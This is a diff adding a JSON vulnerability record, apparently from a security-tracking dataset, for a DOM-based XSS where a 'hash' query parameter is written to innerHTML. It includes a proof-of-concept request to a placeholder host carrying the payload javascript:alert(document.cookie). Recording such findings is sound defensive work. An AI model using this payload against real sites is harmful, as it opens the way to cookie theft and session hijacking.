@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0013",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "页面 hash 参数 DOM 型 XSS",
+  "severity": "medium",
+  "target": {"scheme": "https", "host": "www.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://www.example.com/page?hash=javascript%3Aalert(document.cookie)",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://www.example.com/"
+    },
+    "query": {"hash": "javascript:alert(document.cookie)"},
+    "client_ip": "203.0.113.52"
+  },
+  "description": "hash 参数写入 innerHTML，可执行 javascript: 伪协议"
+}
